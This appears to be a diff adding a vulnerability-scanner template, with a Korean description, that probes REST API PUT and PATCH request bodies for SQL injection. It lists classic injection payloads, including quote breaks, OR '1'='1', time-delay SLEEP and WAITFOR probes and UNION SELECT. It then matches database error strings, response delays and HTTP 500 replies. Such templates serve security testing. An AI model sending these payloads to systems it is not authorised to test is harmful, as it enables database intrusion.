@@ -1,0 +1,39 @@
+id: sqli-put-patch-method
+
+info:
+  name: 'SQL Injection via PUT / PATCH Methods'
+  severity: 'high'
+  description: |
+    REST API의 PUT·PATCH 요청 바디에서 발생하는 SQLi 탐지.
+    수정 기능 엔드포인트(/api/users/1, /api/posts/5 등)가 대상.
+
+definition:
+  method: ['PUT', 'PATCH']
+  position: ['body', 'form_field']
+
+payloads:
+  - "test'"
+  - "test' OR '1'='1"
+  - "test' AND SLEEP(5)--"
+  - "test'; WAITFOR DELAY '0:0:5'--"
+  - "1' UNION SELECT NULL--"
+  - "1 AND 1=1"
+  - "1 AND SLEEP(5)"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'you have an error in your sql syntax'
+      - 'warning: mysql'
+      - 'ora-'
+      - 'syntax error'
+      - 'unclosed quotation mark'
+
+  - type: time
+    delay: 5
+
+  - type: status
+    status:
+      - 500
